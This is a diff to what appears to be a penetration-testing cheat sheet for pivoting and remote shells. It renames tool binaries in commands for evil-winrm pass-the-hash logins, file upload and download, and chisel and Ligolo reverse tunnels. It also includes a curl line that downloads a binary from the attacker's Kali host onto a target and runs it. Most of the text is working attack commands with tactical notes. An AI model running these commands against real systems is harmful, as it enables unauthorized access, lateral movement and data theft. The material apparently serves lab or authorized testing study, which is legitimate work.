@@ -514,7 +514,7 @@ nxc winrm <ip> -u <user> -H <nt>
 evil-winrm -i <ip> -u <user> -p '<pass>'
 evil-winrm -i <ip> -u <user> -H <nt>
 # inside the shell
-upload /tmp/agent.exe C:\\Users\\Public\\agent.exe
+upload /tmp/ligolo_agent.exe C:\\Users\\Public\\ligolo_agent.exe
 download C:\\Users\\<user>\\Desktop\\proof.txt /tmp/proof.txt
 # USE IT
 whoami /all
@@ -1520,14 +1520,14 @@ proxychains -q nmap -Pn -sT -p 22,80,445 <internal>
     look: "A shell on the pivot, no SSH, and the pivot can reach your Kali IP. The server and the file download both listen on Kali. The client runs on the pivot. SOCKS is for a few hosts and needs proxychains on Kali. One R: line is a single port the pivot can see, shown on a localhost port on Kali. A service bound to 127.0.0.1 on the victim is R:local:127.0.0.1:port, not SOCKS. A whole /24 is Ligolo. A finding is session started and the forwarded port answering. connection refused on 8000 means the server is not listening. That is noise. A timeout means the target cannot route to your VPN IP. A wrong-OS binary is noise. Do not use -sS through SOCKS.",
     cmd: `# Kali first
 chisel server -p 8000 --reverse
-file chisel
+file chisel_agent
 # Linux target. Release binary, not the source page.
-curl -o /tmp/chisel http://<KALI>/chisel && chmod +x /tmp/chisel
-/tmp/chisel client <KALI>:8000 R:socks
+curl -o /tmp/chisel_agent http://<KALI>/chisel_agent && chmod +x /tmp/chisel_agent
+/tmp/chisel_agent client <KALI>:8000 R:socks
 # one port: Kali 8081 -> the target's view of an internal web port
-/tmp/chisel client <KALI>:8000 R:8081:<internal>:80
+/tmp/chisel_agent client <KALI>:8000 R:8081:<internal>:80
 # victim loopback. 127.0.0.1 here is the victim. On Kali you then use 127.0.0.1:8081
-/tmp/chisel client <KALI>:8000 R:8081:127.0.0.1:3306
+/tmp/chisel_agent client <KALI>:8000 R:8081:127.0.0.1:3306
 # Kali. /etc/proxychains4.conf ends with: socks5 127.0.0.1 1080
 proxychains -q nmap -Pn -sT -p 22,80,445,3389,5985 <internal>
 curl -sI http://127.0.0.1:8081/
@@ -1548,7 +1548,7 @@ sudo ip tuntap add user $USER mode tun ligolo
 sudo ip link set ligolo up
 ./proxy -selfcert -laddr 0.0.0.0:11601
 # target, release agent, after file says ELF or PE
-./agent -connect <KALI>:11601 -ignore-cert
+./ligolo_agent -connect <KALI>:11601 -ignore-cert
 # typed in the proxy window
 session
 start
